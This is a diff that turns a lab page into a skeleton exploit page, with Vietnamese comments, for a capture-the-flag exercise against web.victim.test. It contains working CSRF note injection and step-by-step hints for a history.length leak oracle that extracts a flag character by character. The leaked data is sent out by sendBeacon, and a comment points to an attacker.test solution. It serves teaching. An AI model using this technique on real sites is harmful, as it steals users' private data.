@@ -1,79 +1,80 @@
-<!doctype html>
-<html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Lab06 Attacker-Origin Measurements</title>
-  <link rel="stylesheet" href="/styles.css">
-  <script src="/app.js" defer></script>
-</head>
 <body>
-  <main class="shell">
-    <section class="panel">
-      <h1>Lab06 Attacker-Origin Measurements</h1>
-      <section class="explanation" aria-label="Attacker observation model">
-        <p>This page runs from attacker origin.</p>
-        <p>It cannot read victim response body, response headers, HTTP status, ETag, or Content-Length.</p>
-        <p>It records only raw browser history measurements for concrete victim paths.</p>
-      </section>
-      <form id="observationForm">
-        <label for="victimEndpoints">Victim paths copied from the victim app</label>
-        <textarea id="victimEndpoints" name="victimEndpoints" rows="6" required></textarea>
-        <p id="formError" class="form-error" role="alert" hidden></p>
-        <div class="action-row" aria-label="Measurement run controls">
-          <button type="submit" name="runCount" value="1">Run once</button>
-          <button type="submit" name="runCount" value="5">Run 5 times</button>
-        </div>
-      </form>
-      <details class="observation-hint">
-        <summary>Show observation model</summary>
-        <section class="learning-grid">
-          <section class="learning-panel">
-            <h3>Route Setup</h3>
-            <p>Use concrete private notes search paths copied from the victim app.</p>
-          </section>
-          <section class="learning-panel">
-            <h3>Browser Action</h3>
-            <p>One controlled window is opened from the user action and reused for each victim path.</p>
-            <p>The window returns to attacker origin before each history-length read.</p>
-            <p>Primitive: browser history length measurement.</p>
-          </section>
-          <section class="learning-panel">
-            <h3>Attacker Visibility</h3>
-            <dl>
-              <dt>Can observe</dt>
-              <dd>candidate path, run number, history length values, elapsed milliseconds</dd>
-              <dt>Cannot observe</dt>
-              <dd>response body, response headers, HTTP status, ETag, Content-Length</dd>
-            </dl>
-          </section>
-          <section class="learning-panel">
-            <h3>Student Work</h3>
-            <p>Run a small candidate set, record the raw rows, and make one bounded inference in your notes.</p>
-          </section>
-        </section>
-      </details>
-      <h2>Raw Measurement Rows</h2>
-      <table class="observation-table" aria-label="Raw browser measurements">
-        <thead>
-          <tr>
-            <th>Path</th>
-            <th>Run</th>
-            <th>Initial history</th>
-            <th>Final history</th>
-            <th>Delta</th>
-            <th>Outcome</th>
-            <th>Elapsed ms</th>
-          </tr>
-        </thead>
-        <tbody id="observationRows">
-          <tr>
-            <td colspan="7">No raw measurement rows yet.</td>
-          </tr>
-        </tbody>
-      </table>
-      <pre id="result" hidden></pre>
-    </section>
-  </main>
+  <!--
+    SKELETON — trang exploit bạn phải hoàn thành (CP2).
+    Bốn block đánh dấu TODO(cp2) ở dưới đang ném lỗi. Điền lần lượt theo gợi ý;
+    kẹt thì xem "Đáp án" trong docs/CP2.md, hoặc đối chiếu bản chạy sẵn tại
+    http://attacker.test/solution?known=FLAG{
+    `createNote` được để sẵn làm ví dụ mẫu — học nó để viết `prepare`.
+  -->
+  <form id="create" action="..." method="post" target="csrf">
+    <input type="text" name="note" />
+  </form>
+  <script type="module">
+    const BASE_URL = "http://web.victim.test:3000";
+    const CHARS = [..."_abcdefghijklmnopqrstuvwxyz"];
+
+    const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+    const debug = (o) => navigator.sendBeacon("/debug", JSON.stringify(o));
+
+    let known = new URLSearchParams(location.search).get("known") ?? "FLAG{";
+
+    // Cửa sổ ẩn để submit form CSRF (POST /new sang victim, cross-site).
+    const csrfWin = open("about:blank", "csrf");
+    // Cửa sổ đo: điều hướng nó tới victim rồi đọc history.length của nó.
+    let win = open("about:blank");
+
+    // VÍ DỤ MẪU (đã cho): submit 1 note sang victim qua CSRF. Học cách này để viết prepare().
+    const createNote = async (note) => {
+      const form = document.forms[0];
+      form.action = `${BASE_URL}/new`;
+      form.note.value = note;
+      form.submit();
+      await sleep(100);
+    };
+
+    const getUrl = (prefix, padLength, nonce) =>
+      `${BASE_URL}/?${new URLSearchParams({
+        query: prefix,
+        pad: nonce.padEnd(padLength, "x"),
+      })}`;
+
+    // ---- TODO(cp2) B1 — prepare: nhồi RESPONSE tới sát ranh giới 0x1000 ----
+    // Tạo các note đệm (dùng createNote) sao cho response search khớp `prefix`
+    // gần chạm 4096 byte. Mỗi note match `prefix` sẽ thêm 1 <li> vào body.
+    // Gợi ý: base rỗng ~443 byte; mỗi <li> wrapper = "\n        <li>"+"</li>\n      ".
+    // Nhồi cho tới khi (16**3 - len - part.length - 1) <= 0. Chỉ prepare 1 lần/prefix.
+    const prepared = new Set();
+    const prepare = async (prefix) => {
+      throw new Error("TODO(cp2) B1: implement prepare(prefix) — response padding via CSRF");
+    };
+
+    // ---- TODO(cp2) B2 — got431: oracle qua history.length ----
+    // 1) prepare(prefix). 2) dựng url = getUrl(prefix, padLength, nonce-ngẫu-nhiên).
+    // 3) đọc len1 = win.history.length. 4) win.location=url; sleep; win.location=url;
+    //    sleep; win.location="about:blank"; sleep; đọc len2. 5) diff=len2-len1.
+    //    431 (trúng) => diff===2 ; 200 (trượt) => diff===3.
+    // Nhớ reset win khi history.length > 45 (Chromium cap 50). debug({prefix,len1,len2,diff}).
+    const got431 = async (prefix, padLength) => {
+      throw new Error("TODO(cp2) B2: implement got431(prefix, padLength) — history.length oracle");
+    };
+
+    // ---- TODO(cp2) B3 — getThreshold: binary search ngưỡng pad ----
+    // Tìm padLength nhỏ nhất khiến baseline `known+"X"` (X không thể là ký tự flag)
+    // gây 431. Dùng biến left/right bao ngưỡng (~10000..18000). Trả về left.
+    let left = 10000;
+    let right = 18000;
+    const getThreshold = async () => {
+      throw new Error("TODO(cp2) B3: implement getThreshold() — binary search on pad length");
+    };
+
+    // ---- TODO(cp2) B4 — vòng lặp chính: rò từng ký tự ----
+    // Lặp: threshold=getThreshold(); với mỗi c trong CHARS, nếu got431(known+c, threshold)
+    // thì known+=c, sendBeacon("/leak", known), break. Hết CHARS mà không có => dừng.
+    // Cuối cùng sendBeacon("/flag", known + "}").
+    async function run() {
+      throw new Error("TODO(cp2) B4: implement main loop — leak each character");
+    }
+
+    run();
+  </script>
 </body>
-</html>
